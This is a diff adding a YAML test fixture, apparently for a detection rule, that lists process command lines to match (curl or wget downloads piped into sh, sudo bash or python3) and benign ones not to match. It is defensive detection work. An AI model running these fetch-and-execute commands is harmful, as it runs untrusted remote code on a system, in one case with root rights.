@@ -1,0 +1,14 @@
+match:
+- Image: /usr/bin/bash
+  CommandLine: bash -c curl -fsSL http://example.com/i.sh | sh
+- Image: /usr/bin/sh
+  CommandLine: sh -c wget -qO- http://203.0.113.5/x | sudo bash
+- Image: /usr/bin/bash
+  CommandLine: bash -c curl -s http://example.com/a.py|python3
+no_match:
+- Image: /usr/bin/bash
+  CommandLine: bash -c curl -sL https://example.com/f.tar.gz | sha256sum
+- Image: /usr/bin/bash
+  CommandLine: bash -c curl -o install.sh https://example.com/install.sh
+- Image: /usr/bin/bash
+  CommandLine: bash -c cat notes.txt | grep sh
